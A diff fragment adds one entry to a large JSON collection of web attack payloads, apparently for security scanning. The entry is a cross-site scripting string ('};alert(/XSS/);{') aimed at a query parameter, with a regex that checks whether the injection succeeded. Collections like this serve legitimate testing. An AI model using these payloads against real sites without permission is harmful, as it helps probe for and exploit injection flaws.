@@ -164360,5 +164360,16 @@
       "expected_status_code": 200,
       "success_regex": "<script|onerror|onload|alert\\(|javascript:"
     }
+  },
+  {
+    "payload_id": "OWP-474944",
+    "vulnerability_category": "Injection (XSS)",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "};alert(/XSS/);{",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "<script|onerror|onload|alert\\(|javascript:"
+    }
   }
 ]
